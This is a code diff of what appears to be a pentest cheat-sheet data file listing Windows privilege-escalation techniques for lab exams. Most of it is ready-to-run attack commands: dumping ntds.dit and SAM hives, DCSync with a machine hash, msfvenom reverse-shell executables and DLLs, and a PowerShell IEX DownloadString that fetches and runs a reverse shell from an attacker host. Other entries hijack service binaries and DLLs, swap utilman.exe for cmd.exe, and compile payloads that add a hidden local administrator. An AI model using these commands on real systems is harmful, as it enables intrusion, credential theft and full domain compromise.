+set metadata C:\\Windows\\Temp\\meta.cab
+set context clientaccessible
+set context persistent
+begin backup
+add volume C: alias cdrive
+create
+expose %cdrive% E:
+end backup
+"""
+
+# 2. Convert it to Windows line endings, then upload it to the target
+unix2dos script.txt
+
+# 3. Run diskshadow - exposes a shadow copy of C: as drive E: (target)
+diskshadow /s script.txt
+
+# 4. Copy ntds.dit and the SYSTEM hive from E: in backup mode (target)
+robocopy /b E:\\Windows\\ntds . ntds.dit
+robocopy /b E:\\Windows\\System32\\config system SYSTEM
+
+# 5. Download ntds.dit and SYSTEM to your attacker machine
+...
+
+# 6. Dump all domain hashes from ntds.dit + SYSTEM (attacker machine)
+secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL`
+                    },
+                ],
+                code_language: powershell
+            },
+            {
+                title: "SeRestorePrivilege",
+                description: "SeRestorePrivilege: write any file - hijack a SYSTEM binary or service.",
+                code: ``,
+                command_list: [
+                    {
+                        "description": "Check your privileges (whoami /priv)",
+                        "command": `# 1. List your token privileges - SeRestorePrivilege must be listed
+whoami /priv
+
+# 2. Look up every listed privilege in Priv2Admin to see how it leads to SYSTEM
+# Reference: https://github.com/gtworek/Priv2Admin
+
+# Reference (original tool): https://github.com/xct/SeRestoreAbuse
+# Reference (fork): https://github.com/N1et/SeRestoreAbuseWithRevShell
+# Reference: https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens.html
+# Note: lets you write any file regardless of its ACL - use 'move', not 'copy'`
+                    },
+                    {
+                        "description": "SeRestoreAbuse.exe (reverse shell as SYSTEM)",
+                        "command": `# 1. Download the pre-compiled SeRestoreAbuse.exe:
+# https://github.com/N1et/SeRestoreAbuseWithRevShell/tree/main/x64/Release
+....
+
+# 2. Upload the .exe to the target and start a listener (attacker machine)
+rlwrap nc -lvnp {{LPORT}}
+
+# 3. Run it on the target - the shell connects back as SYSTEM
+.\\SeRestoreAbuse.exe -revshell {{LHOST}}:{{LPORT}}`
+                    },
+                    {
+                        "description": "Replace utilman.exe with cmd.exe (requires RDP)",
+                        "command": `# 1. Rename utilman.exe to utilman.old and cmd.exe to utilman.exe (target machine)
+move C:\\Windows\\System32\\utilman.exe C:\\Windows\\System32\\utilman.old
+move C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\utilman.exe
+
+# 2. Connect to the target with RDP (no need to log in)
+rdesktop {{RHOST}}
+
+# 3. On the login screen press 'Windows key + U' - opens cmd.exe as SYSTEM
+...
+`
+                    },
+                ],
+                code_language: powershell
+            },
+            {
+                title: "SeManageVolumePrivilege",
+                description: "SeManageVolumePrivilege: write access to C:\\ - plant a DLL a SYSTEM process loads.",
+                code: ``,
+                command_list: [
+                    {
+                        "description": "Check your privileges (whoami /priv)",
+                        "command": `# 1. List your token privileges - SeManageVolumePrivilege must be listed
+whoami /priv
+
+# 2. Look up every listed privilege in Priv2Admin to see how it leads to SYSTEM
+# Reference: https://github.com/gtworek/Priv2Admin
+
+# Reference: https://medium.com/@0xrave/nagoya-proving-grounds-practice-walkthrough-active-directory-bef41999b46f
+# Reference: https://systemweakness.com/proving-grounds-practise-active-directory-box-access-79b1fe662f4d`
+                    },
+                    {
+                        "description": "Hijack tzres.dll (trigger: systeminfo)",
+                        "command": `# 1. Download SeManageVolumeExploit.exe and upload it to the target
+wget https://github.com/CsEnox/SeManageVolumeExploit/releases/download/public/SeManageVolumeExploit.exe
+
+# 2. Run it: Users get full control over C:\\ (check with icacls)
+SeManageVolumeExploit.exe
+
+# 3. Generate a reverse shell DLL named tzres.dll and upload it to the target
+msfvenom -a x64 -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o tzres.dll
+
+# 4. Copy tzres.dll into the 'wbem' directory (target machine)
+copy tzres.dll C:\\Windows\\System32\\wbem\\tzres.dll
+
+# 5. Start a listener on your attacker machine
+create a listener (e.g. : rlwrap nc -lvnp {{LPORT}})
+
+# 6. Trigger the DLL: systeminfo makes WMI load tzres.dll - the shell connects back
+systeminfo`
+                    },
+                    {
+                        "description": "Hijack Printconfig.dll (trigger: COM object)",
+                        "command": `# Reference: https://github.com/Daniel-Ayz/OSCP
+# Note: first do steps 1-3 of the 'tzres.dll' entry, naming the DLL Printconfig.dll
+
+# 1. Copy Printconfig.dll to the print driver folder (answer Yes to overwrite)
+copy Printconfig.dll C:\\Windows\\System32\\spool\\drivers\\x64\\3\\
+
+# 2. Start a listener on your attacker machine
+rlwrap nc -lvnp {{LPORT}}
+
+# 3. Trigger the DLL by creating the print COM object (PowerShell, target)
+powershell
+$type = [Type]::GetTypeFromCLSID("{854A20FB-2D44-457D-992F-EF13785D2B51}")
+$object = [Activator]::CreateInstance($type)
+
+# 4. The listener should now receive a shell as NT AUTHORITY\\SYSTEM
+
+# Note: other trigger (WER): https://github.com/sailay1996/WerTrigger/tree/master`
+                    },
+                ],
+                code_language: powershell
+            },
+            {
+                title: "SeLoadDriverPrivilege (TODO)",
+                description: "SeLoadDriverPrivilege: load a vulnerable driver (not worked out yet, see refs).",
+                code: `# Requirements:
+<...>
+
+TODO!
+# References:
+# https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges#seloaddriverprivilege
+# https://github.com/JoshMorrison99/SeLoadDriverPrivilege
+
+# Exploitation:
+<...>`,
+                code_language: powershell
+            },
+            {
+                title: "Low-privileged service account (FullPowers)",
+                description: "Restore the stripped privileges of LOCAL/NETWORK SERVICE with FullPowers.",
+                code: `# Requirements:
+# - A shell as LOCAL SERVICE or NETWORK SERVICE with only a few privileges
+
+# Explanation:
+# FullPowers runs a task as the same account, restoring its default privileges
+# (incl. SeImpersonatePrivilege) - then continue with 'SeImpersonatePrivilege'
+    
+# Reference:
+- https://github.com/itm4n/FullPowers
+
+# 1. Check the restored privileges (look for SeImpersonatePrivilege)
+./FullPowers.exe -c 'whoami /priv'
+
+# 2. Spawn a reverse shell with the restored privileges
+# Note: host Invoke-PowerShellTcp.ps1 on port 80 and start a listener first
+./FullPowers.exe -c 'powershell IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress {{LHOST}} -Port {{LPORT}}'`,
+                code_language: bash,
+            },
+        ]
+    },
+    {
+        chapter: "6. Escalation path: privileged groups",
+        checks: [
+            {
+                title: "Server Operators",
+                description: "Server Operators: reconfigure a SYSTEM service to run your payload.",
+                code: `# Requirements:
+# - Membership of 'Server Operators' (whoami /groups) - a domain controller group
+
+# Explanation:
+# Reference: https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges#server-operators
+# Server Operators administer DCs and have these rights:
+# Allow log on locally
+# Back up files and directories
+# Change the system time
+# Change the time zone
+# Force shutdown from a remote system
+# Restore files and directories
+# Shut down the system
+# Note: they can also reconfigure and restart most services - abused below
+    
+# References:
+- https://www.hackingarticles.in/windows-privilege-escalation-server-operator-group/
+- https://adminions.ca/books/windows-attacks-and-enumerations/page/windows-local-privilege-escalation
+
+# 1. Start a listener (attacker machine)
+rlwrap nc -lvnp {{LPORT}}
+
+# 2. Generate a reverse shell .exe and upload it (example: evil-winrm 'upload')
+msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > reverse.exe
+upload reverse.exe
+
+# 3. Point the binPath of service 'vss' to your uploaded shell (target)
+sc.exe config vss binPath="C:\\Path\\reverse.exe"
+
+# 4. Stop the 'vss' service (target machine)
+sc.exe stop vss
+
+# 5. Start 'vss' - runs your shell as SYSTEM (a timeout error is normal)
+sc.exe start vss`,
+                code_language: bash,
+            },
+            {
+                title: "Backup Operators (remote)",
+                description: "Backup Operators: save a DC's hives remotely, then DCSync with its machine hash.",
+                code: `# Requirements:
+# - Credentials of a 'Backup Operators' member (only tested in an AD environment)
+# - Run from your attacker machine (impacket)
+
+# Explanation:
+# Backup Operators may remotely save the SAM, SYSTEM and SECURITY hives;
+# the machine account hash in them allows a DCSync of ntds.dit
+    
+# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/sam-and-lsa-secrets
+
+# 1. Remotely save the SAM, SYSTEM and SECURITY hives to the SYSVOL share
+reg.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}} save -keyName 'HKLM\\SAM' -o '\\\\{{RHOST}}\\SYSVOL\\'
+reg.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}} save -keyName 'HKLM\\SYSTEM' -o '\\\\{{RHOST}}\\SYSVOL\\'
+reg.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}} save -keyName 'HKLM\\SECURITY' -o '\\\\{{RHOST}}\\SYSVOL\\'
+
+# 2. Download SAM, SYSTEM and SECURITY from SYSVOL (e.g. smbclient)
+...
+
+# 3. Dump hashes and LSA secrets - note the machine account hash ($MACHINE.ACC)
+secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL
+
+# 4. DCSync all domain hashes with the machine account (or an admin) hash
+secretsdump.py -hashes '{{HASH}}' '{{DOMAIN}}'.'{{ROOTDNS}}'/'{{USERNAME}}'\@{{RHOST}}
+
+# Example: DCSync as machine account 'DC01$' (lab domain medtech.com)
+secretsdump.py -hashes 'aad3b435b51404eeaad3b435b51404ee:0553a08c0df714d3fa0d681e25640909' 'medtech'.'com'/'DC01\$'@192.168.42.10`,
+                code_language: bash,
+            },
+            {
+                title: "UAC Elevation via RDP",
+                description: "Filtered UAC token? 'Run as administrator' via RDP unlocks all privileges.",
+                code: `# Requirements:
+# - Membership of a privileged group (e.g. Backup Operators, Server Operators)
+# - You have RDP access to the target machine
+
+# Explanation:
+# When a member of a privileged group logs in, UAC creates two tokens:
+# - Filtered token (default): dangerous privileges are stripped
+# - Full token (locked): all group privileges are present
+#
+# "Run as administrator" with your OWN credentials unlocks the full token,
+# which reveals privileges such as SeBackupPrivilege and SeRestorePrivilege.
+
+# Reference:
+- https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/privileged-groups-and-token-privileges
+
+# 1. Connect to the target with RDP (attacker machine)
+xfreerdp3 /v:'{{RHOST}}' /u:'{{USERNAME}}' /p:'{{PASSWORD}}'
+
+# 2. Run CMD/PowerShell as administrator with YOUR OWN credentials:
+# GUI: right-click CMD > "Run as administrator" > enter the credentials
+
+# 3. Verify the extra privileges in the elevated window
+whoami /priv
+
+# 4. Continue with the matching check in chapter 5:
+# - SeBackupPrivilege     → Dump SAM/SYSTEM, extract hashes
+# - SeRestorePrivilege    → Overwrite system files, DLL hijacking
+# - SeLoadDriverPrivilege → Load malicious drivers`,
+                code_language: bash,
+            },
+        ]
+    },
+    {
+        chapter: "7. Escalation path: Windows services",
         checks: [
             {
                 title: "Escalation via 'service binary hijacking'",
-                description: "replace the binary of a service, running as NT Authority/system, but that you can control also",
-                code: `##### REQUIREMENTS:
-# - You have privileges over an existing service executable (write permissions) OR
-# - You have privileges over the folder containing the service executable (write permissions)
-# - you can restart the service or restart the machine
+                description: "Writable SYSTEM service binary: replace it and restart the service.",
+                code: ``,
+                command_list: [
+                    {
+                        "description": "Find: writable service binaries & restart rights (one-liner, works over WinRM)",
+                        "command": `# Requirements:
+# - Write permissions on a service executable, or on the folder that contains it
+# - Rights to restart the service, or SeShutdownPrivilege to reboot
 
-##### DESCRIPTION:
-# You can replace a service binary with a malicious one, by doing so when the service is restarted, it will execute your malicious binary with SYSTEM privileges.
-
-##### NOTE:
-# When using a network logon such as WinRM or a bind shell, Get-CimInstance and Get-Service will result in a "permission denied" error when querying for services with a non-administrative user. Using an interactive logon such as RDP solves this problem.
-
-##### START EXPLOITATION
-
-# 1A. evil-winrm enchanced version
+# 1. List non-Windows services: account, path, CanRestart and Writable binary
+# Note: reads registry + ACLs, so it also works over WinRM / a reverse shell
 $results=@(); Get-ItemProperty "registry::HKLM\\System\\CurrentControlSet\\Services\\*" | Where-Object {$_.ImagePath -and $_.ImagePath -notmatch "system32|sysWOW64"} | ForEach-Object { $svc=$_.PSChildName; $bin=($_.ImagePath -replace '"','') -split '\\s+[-/]' | Select -First 1; $bin=$bin.Trim(); $runAs=if($_.ObjectName){$_.ObjectName}else{"LocalSystem"}; $canRestart=$false; $sd=(sc.exe sdshow $svc 2>$null)|?{$_ -match '^D:'};$sd=$sd-join''; [regex]::Matches($sd,'\\(A;;([^;]*?);;;(BU|WD|AU|IU)\\)') | %{ $rights=$_.Groups[1].Value; if($rights -match 'RP' -and $rights -match 'WP'){$canRestart=$true} }; $writable=$false; if(Test-Path $bin -EA Silent){$acl=icacls $bin 2>$null|Out-String; if($acl -match 'BUILTIN\\\\Users.*(F|M|W)|Everyone.*(F|M|W)|Authenticated Users.*(F|M|W)'){$writable=$true}}; $results+=[PSCustomObject]@{Service=$svc;RunAs=$runAs;Path=$bin;CanRestart=$canRestart;Writable=$writable} }; $results | Format-Table -AutoSize; $exploitable=($results|?{$_.CanRestart -or $_.Writable}).Count; if($exploitable){"[+] $exploitable exploitable service(s) found!"}else{"[-] No exploitable services found"}
 
-# 1B. manual: Identify services running (permissions required - interactive logon such as RDP)
-Get-CimInstance -ClassName win32_service | Select Name,State,PathName | Where-Object {$_.State -like 'Running'} | Where-Object { $_.PathName -notlike 'C:\\Windows\\System32*' }
+# 2. Writable = True and RunAs = LocalSystem? -> see the 'Exploit' entry`
+                    },
+                    {
+                        "description": "Find: running services outside System32 (Get-CimInstance, needs RDP)",
+                        "command": `# Note: over WinRM or a shell a non-admin gets "permission denied" - use RDP
 
-# 1C. manual: Identify services running (Alternative without extra permissions - utilizing get-process with get-childitem)
-Get-Process | Select-Object -ExpandProperty ProcessName -Unique | ? { $_ -notmatch "^(svchost|csrss|wininit|services|lsass|smss|winlogon|spoolsv|dwm|dllhost|taskhostw|sihost|RuntimeBroker|explorer|ctfmon|conhost|fontdrvhost|MsMpEng|NisSrv|WmiPrvSE|System|Idle|audiodg|SearchIndexer|cmd|powershell)$" } | % { $proc=$_; $found=Get-ChildItem -Path (Get-ChildItem C:\\ -Directory | ? { $_.Name -notmatch "^(Windows|PerfLogs|\\$Recycle\\.Bin|System Volume Information)$" }).FullName -Recurse -Include "$proc.exe" -EA 0 | Select-Object -First 1; if ($found) { [PSCustomObject]@{Name=$proc; Path=$found.FullName} } }
-
-# 1D. automated: Using PowerUp.ps1 (requires powershell execution policy to be bypassed) 
+# 1. List running services outside System32 - check each PathName with icacls
+Get-CimInstance -ClassName win32_service | Select Name,State,PathName | Where-Object {$_.State -like 'Running'} | Where-Object { $_.PathName -notlike 'C:\\Windows\\System32*' }`
+                    },
+                    {
+                        "description": "Find: binaries of running processes (Get-Process, no extra permissions)",
+                        "command": `# 1. Map non-default running processes to their .exe on disk - check each with icacls
+# Note: slow; not every process is a service - confirm with sc.exe qc <SERVICENAME>
+Get-Process | Select-Object -ExpandProperty ProcessName -Unique | ? { $_ -notmatch "^(svchost|csrss|wininit|services|lsass|smss|winlogon|spoolsv|dwm|dllhost|taskhostw|sihost|RuntimeBroker|explorer|ctfmon|conhost|fontdrvhost|MsMpEng|NisSrv|WmiPrvSE|System|Idle|audiodg|SearchIndexer|cmd|powershell)$" } | % { $proc=$_; $found=Get-ChildItem -Path (Get-ChildItem C:\\ -Directory | ? { $_.Name -notmatch "^(Windows|PerfLogs|\\$Recycle\\.Bin|System Volume Information)$" }).FullName -Recurse -Include "$proc.exe" -EA 0 | Select-Object -First 1; if ($found) { [PSCustomObject]@{Name=$proc; Path=$found.FullName} } }`
+                    },
+                    {
+                        "description": "Find: modifiable service binaries (PowerUp)",
+                        "command": `# 1. Load PowerUp.ps1 and list services whose binary you can modify
 Set-ExecutionPolicy RemoteSigned -Scope CurrentUser
 . .\\PowerUp.ps1 
-Get-ModifiableServiceFile
-
-# 2. retrieve the permissions of the service binary (F= full control, M= modify, RX= read & execute, R= read, W= write)
+Get-ModifiableServiceFile`
+                    },
+                    {
+                        "description": "Exploit: replace the binary & restart the service",
+                        "command": `# 1. Binary ACL: need F, M or W for your user/group
 icacls.exe "C:\\Path\\to\\service.exe"
 
-# 3. create a malicious payload, e.g.:
+# 2. Save this payload as payload.c (adds local admin 'tempUserG', attacker machine)
 
 ### --- START PAYLOAD --- ###
 
@@ -248,58 +830,143 @@ int main ()
 }
 ### --- END PAYLOAD --- ###
 
-# COMPILE COMMAND:
+# 3. Compile the payload into a 64-bit .exe (attacker machine)
 x86_64-w64-mingw32-gcc payload.c -o payload.exe
 
-# 4. transfer and replace the service binary with your malicious payload
+# 4. Upload payload.exe and overwrite the service binary (back up the original)
 copy payload.exe "C:\\Path\\to\\service.exe"
 
-# 5. restart the service to execute your payload with SYSTEM privileges
-# OPTION 1: restart service
+# 5a. Restart the service - it runs your payload as SYSTEM
 sc.exe stop <SERVICENAME> # net stop <SERVICENAME>
 sc.exe start <SERVICENAME> # net start <SERVICENAME>
 
-# OPTION 2: restart the machine - check whoami /priv for 'SeShutdownPrivilege' privilege
+# 5b. Or reboot if the service auto-starts - requires SeShutdownPrivilege
 shutdown /r /t 0
 
-# 6. verify that your user has been added
-Get-LocalGroupMember administrators
+# 6. Verify that tempUserG is now a member of the local Administrators group
+Get-LocalGroupMember administrators`
+                    },
+                ],
+                code_language: powershell,
+            },
+            {
+                title: "Escalation via weak service permissions (binpath)",
+                description: "SERVICE_CHANGE_CONFIG on a SYSTEM service: point its binpath to your payload.",
+                code: `# Explanation: reconfigure a SYSTEM service's binpath = run as SYSTEM
+                
+# 1. Download accesschk64.exe (Sysinternals) and upload it to the target
+# https://learn.microsoft.com/nl-nl/sysinternals/downloads/accesschk
+# or directly from: https://live.sysinternals.com/accesschk.exe
 
-##### END EXPLOITATION`,
+# 2. List services "Everyone" can modify (repeat for your user and groups)
+accesschk64.exe -uwcv Everyone * /accepteula
+
+# 3. Look for RW services with SERVICE_CHANGE_CONFIG, e.g.:
+#    RW daclsvc
+#          SERVICE_QUERY_STATUS
+#          SERVICE_QUERY_CONFIG
+#          ...
+#          SERVICE_CHANGE_CONFIG  <--- This is crucial
+
+# 4. Check which sc works (in PowerShell 'sc' is Set-Content - use sc.exe)
+sc -h
+sc.exe -h
+
+# 5. Show the config - note BINARY_PATH_NAME (to restore) and the run-as user
+sc qc <SERVICENAME>
+sc.exe qc <SERVICENAME>
+
+# Example output:
+# BINARY_PATH_NAME: C:\\Program Files\\...\\daclsvc.exe
+
+# 6a. Point binpath to your payload (the space after 'binpath=' is required)
+sc config daclsvc binpath= "C:\\Temp\\revshell.exe"
+
+# 6b. Or to a command, e.g. add your user to the local Administrators
+sc config daclsvc binpath= "net localgroup administrators <CURRENTUSER> /add"
+
+# 7. Start the service - runs as SYSTEM (a start error is normal for a command)
+sc start daclsvc       
+`,
+                code_language: powershell,
+            },
+            {
+                title: "Escalation via 'Unquoted Service Paths'",
+                description: "Unquoted service path: plant your payload at a writable partial path.",
+                code: `# Requirements:
+# - Write access to one of the folders in the unquoted service path
+# - Rights to restart the service, or SeShutdownPrivilege to reboot
+
+# Reference:
+https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook/blob/master/Notes/UnquotedServicePath.md
+
+# Explanation: for C:\\Program Files\\Some Folder\\Service.exe Windows tries:
+# C:\\Program.exe
+# C:\\Program Files\\Some.exe
+# C:\\Program Files\\Some Folder\\Service.exe
+
+# 1. Load PowerUp.ps1 and list services with an unquoted path
+Set-ExecutionPolicy RemoteSigned -Scope CurrentUser
+. .\\PowerUp.ps1
+Get-ServiceUnquoted -Verbose
+
+# 2. Pick one with a writable ModifiablePath, LocalSystem and CanRestart, e.g.:
+# ServiceName\t: GammaService
+# Path\t\t\t: C:\\Program Files\\Enterprise Apps\\Current Version\\GammaServ.exe
+# ModifiablePath : @{ModifiablePath=C:\\; IdentityReference=NT AUTHORITY\\Authenticated Users;
+#\t\t\t\tPermissions=System.Object[]}
+# StartName\t: LocalSystem
+# AbuseFunction\t: Write-ServiceBinary -Name 'GammaService' -Path <HijackPath>
+# CanRestart\t: True
+
+# For this example path, Windows tries to run:
+# C:\\Program.exe
+# C:\\Program Files\\Enterprise.exe
+# C:\\Program Files\\Enterprise Apps\\Current.exe
+# C:\\Program Files\\Enterprise Apps\\Current Version\\GammaServ.exe
+
+# 3. Copy your payload to a partial path in a writable folder
+copy shell.exe "C:\\Program Files\\Some.exe"
+
+# 4a. Start (or restart) the vulnerable service
+sc start unquotedsvc
+
+# 4b. Or reboot the machine - requires SeShutdownPrivilege
+shutdown /r /t 0`,
                 code_language: powershell,
             },
             {
                 title: "Escalation via 'DLL service hijacking'",
-                description: "replace the binary of a service, running as NT Authority/system, but that you can control also",
-                code: `##### REQUIREMENTS:
+                description: "Plant a DLL that a privileged process loads but cannot find (or you can overwrite).",
+                code: `# Requirements:
 - You have privileges over an existing service DLL (write permissions)
 - you can restart the service or restart the machine (or you want to wait for another user to start the app)
 
-##### DESCRIPTION:
+# Explanation:
 You can replace a service DLL with a malicious one, by doing so when the service is (re)started, it will execute your malicious DLL with high-level privileges.
 
-##### START EXPLOITATION
-
-# 1. identify installed applications on the system
+# 1. List installed applications - pick third-party apps/services to trace
 Get-ItemProperty "HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*" | select displayname,InstallLocation
 Get-ItemProperty "HKLM:\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*" | select displayname,InstallLocation
 
-# 2. copy over 'nttrace.exe' and 'nttrace.cfg' to the target machine (in the same directory)
-# https://github.com/rogerorr/NtTrace/releases/tag/v1.1
+# 2. Upload nttrace.exe + nttrace.cfg (same folder) and trace the app
+# Download: https://github.com/rogerorr/NtTrace/releases/tag/v1.1
 nttrace.exe ../../../filezilla/INTERSTING_APP.exe > trace.txt 2>&1
 
-# 3. filter the trace.txt for loaded DLLs (look for 'NtOpenSection' and 'NtQueryAttributesFile' after each other)
+# 3. Filter trace.txt for missing non-system DLLs -> trace_filtered.txt
+# Note: manually, look for 'NtOpenSection' followed by 'NtQueryAttributesFile'
 $k=(gp "HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\KnownDLLs").PSObject.Properties.Value-match'\\.dll$';$sys='(?i)(^api-ms-|^ext-ms-|MPR|NETAPI32|POWRPROF|IPHLPAPI|VERSION|UxTheme|OLEACC|WINMM|NETUTILS|BCRYPT|SRVCLI|NTASN1|UMPDC|MSASN1|msimg32|CFGMGR32|PROPSYS|Secur32|WININET|WTSAPI32|USERENV|SSPICLI|CRYPTBASE|ncrypt|profapi|msftedit|apphelp|iertutil|urlmon|CRYPT32|WLDAP32|imagehlp|DPAPI|WINTRUST|SHELL32|SHLWAPI|KERNELBASE|ntdll|kernel32|user32|advapi32|ole32|gdi32|comctl32|comdlg32|rpcrt4|msvcrt|ws2_32|sechost|setupapi|clbcatq|imagehlp)\\.dll';gc .\\trace.txt|?{$l=$_;$_ -match'\\.dll'-and$_ -match'NOT_FOUND|cannot find'-and$_ -notmatch'System32|SystemResources'-and$_ -notmatch$sys-and!($k|?{$l-match"(?i)\\b$_\\b"})}|select -Unique > trace_filtered.txt
 
-# 4. create a malicious DLL (see example below) and name it as one of the missing DLL
+# 4. Name the DLL below after a missing one; put it in a writable search-order folder
 move malicious.dll "C:\\Path\\to\\missing.dll"
 
-# 5. restart the service, or wait for someone to start the application that loads the DLL
+# 5. Restart the service, or wait until someone starts the application
 ...
 
-# 6. verify that your user has been added (if payload below is used)
+# 6. Verify that 'tempUserG' was created (when using the payload below)
 net user
 
+# Payload: adds local admin 'tempUserG' and disables remote UAC token filtering
 ### - start MALICIOUS DLL payload - ###
 
 #include <windows.h>
@@ -345,842 +1012,241 @@ LPVOID lpReserved ) // Reserved
 
 ### - end MALICIOUS DLL payload - ###
 
-# COMPILE COMMAND:
+# Compile the payload as a 64-bit DLL (attacker machine)
 x86_64-w64-mingw32-gcc dll.cpp --shared -o output.dll
 
-### - DLL Search order - ###
-# the search order of DLLs is as follows: https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order
+# Note: DLL search order (a writable folder earlier in this list wins):
+# Reference: https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order
 1. The directory from which the application loaded.
 2. The system directory.
 3. The 16-bit system directory.
 4. The Windows directory. 
 5. The current directory.
-6. The directories that are listed in the PATH environment variable.
-
-##### END EXPLOITATION`,
+6. The directories that are listed in the PATH environment variable.`,
                 code_language: powershell,
             },
             {
-                title: "Escalation via 'Unquoted Service Paths'",
-                description: "When a service executable path is not enclosed in quotes, Windows attempts to execute every possible path segment before the space. This can lead to privilege escalation if you can place a malicious executable in one of these paths.",
-                code: `##### REQUIREMENTS:
-# - You have write permissions to one of the directories in the unquoted service path
-
-##### REFERENCE:
-https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook/blob/master/Notes/UnquotedServicePath.md
-
-##### DESCRIPTION:
-# Unquoted service paths occur when the service binary is defined without quotes in the registry. For example, if the service binary path is: "C:\\Program Files\\Some Folder\\Service.exe", Windows will attempt to run:
-# C:\\Program.exe
-# C:\\Program Files\\Some.exe
-# C:\\Program Files\\Some Folder\\Service.exe
-
-##### START EXPLOITATION
-
-# 1. use PowerUp.ps1 to find unquoted service paths:
-Set-ExecutionPolicy RemoteSigned -Scope CurrentUser
-. .\\PowerUp.ps1
-Get-ServiceUnquoted -Verbose
-
-# 2. identify the hijackable paths (ones you have write permissions to), for example:
-# ServiceName\t: GammaService
-# Path\t\t\t: C:\\Program Files\\Enterprise Apps\\Current Version\\GammaServ.exe
-# ModifiablePath : @{ModifiablePath=C:\\; IdentityReference=NT AUTHORITY\\Authenticated Users;
-#\t\t\t\tPermissions=System.Object[]}
-# StartName\t: LocalSystem
-# AbuseFunction\t: Write-ServiceBinary -Name 'GammaService' -Path <HijackPath>
-# CanRestart\t: True
-
-# in this case, the path to the binary is 'C:\\Program Files\\Enterprise Apps\\Current Version\\GammaServ.exe', which means Windows will attempt to run:
-# C:\\Program.exe
-# C:\\Program Files\\Enterprise.exe
-# C:\\Program Files\\Enterprise Apps\\Current.exe
-# C:\\Program Files\\Enterprise Apps\\Current Version\\GammaServ.exe
-
-# 3. place your malicious payload in one of the paths Windows will attempt to run:
-copy shell.exe "C:\\Program Files\\Some.exe"
-
-# 4A. start or restart the vulnerable service
-sc start unquotedsvc
-
-# 4B. or restart the machine - check whoami /priv for 'SeShutdownPrivilege' privilege
-shutdown /r /t 0
-
-##### END EXPLOITATION`,
-                code_language: powershell,
-            },
-            {
-                title: "Escalation via 'binary paths'",
-                description: "Escalate privileges from a service, running as NT Authority/system, but that you can control also",
-                code: `# Explanation:
-# By identifying a service that runs as SYSTEM and allows you to modify its configuration, you can change the service's binary path to a file you control. When the service starts, it executes your chosen file with SYSTEM-level privileges, effectively escalating your privileges.
-                
-# 1. Download accesschk64.exe from Sysinternals:
-# https://learn.microsoft.com/nl-nl/sysinternals/downloads/accesschk
-# or directly from: https://live.sysinternals.com/accesschk.exe
-# Transfer this binary onto the target Windows machine.
-
-# 2. Use accesschk64 to find services writable by "Everyone" (OR THE GROUP YOU ARE PART OF):
-accesschk64.exe -uwcv Everyone * /accepteula
-
-# 3. Review the output. Look for any service entries that return with RW (Read/Write) permissions.
-#    For example:
-#    RW daclsvc
-#          SERVICE_QUERY_STATUS
-#          SERVICE_QUERY_CONFIG
-#          ...
-#          SERVICE_CHANGE_CONFIG  <--- This is crucial
-
-#    If you see SERVICE_CHANGE_CONFIG permissions, you can potentially modify the service's binary path.
-
-# check if you have sc or sc.exe installed
-sc -h
-sc.exe -h
-
-# 4. Confirm the services current binary path:
-sc qc <SERVICENAME>
-sc.exe qc <SERVICENAME>
-
-# This might return something like:
-# BINARY_PATH_NAME: C:\\Program Files\\...\\daclsvc.exe
-
-# 5. Change the services binary path to a payload of your choice (the space after the 'binpath= ' is correct!):
-sc config daclsvc binpath= "C:\\Temp\\revshell.exe"
-
-# Or a command
-sc config daclsvc binpath= "net localgroup administrators <CURRENTUSER> /add"
-
-# Note: Ensure "revshell.exe" (or your chosen executable) is present in the specified location. This may also be a shell command
-
-# 6. Start the service, which will now execute your chosen binary or command with SYSTEM-level privileges:
-sc start daclsvc       
-`,
-                code_language: powershell,
-            },
-            {
-                title: "Escalation via 'scheduled tasks'",
-                description: "Retrieve the running scheduled tasks, and analyze them",
-                code: `# 1. basic command to retrieve all scheduled tasks with detailed information
-# mind the following fields: Taskname, Next run time, Author, Task to run                
-schtasks /query /fo LIST /v
- 
-# 2. search for scheduled tasks executing in the next 10 minutes
-$now=Get-Date; $window=$now.AddMinutes(10); $results=Get-ScheduledTask | Where-Object {$_.State -ne 'Disabled'} | ForEach-Object { $info=$_ | Get-ScheduledTaskInfo; if($info.NextRunTime -and $info.NextRunTime -ge $now -and $info.NextRunTime -le $window){ $bin=$_.Actions.Execute; $args=$_.Actions.Arguments; $delta=$info.NextRunTime-$now; "\`n  [!] $($_.TaskName)\`n      Runs In:     $([math]::Floor($delta.TotalMinutes))m $($delta.Seconds)s\`n      Next Run:    $($info.NextRunTime.ToString('yyyy-MM-dd HH:mm:ss'))\`n      Binary:      $(if($bin){$bin}else{'(none)'})\`n      Arguments:   $(if($args){$args}else{'(none)'})\`n      Run As:      $(if($_.Principal.UserId){$_.Principal.UserId}else{'(none)'})\`n      Run Level:   $($_.Principal.RunLevel)\`n      Task Path:   $($_.TaskPath)" }}; if($results){$results}else{Write-Host "No tasks scheduled in the next 10 minutes."}
-
-# 3. more comprehensive and user-friendly command to list all scheduled tasks that are in 'ready' or 'running' state.
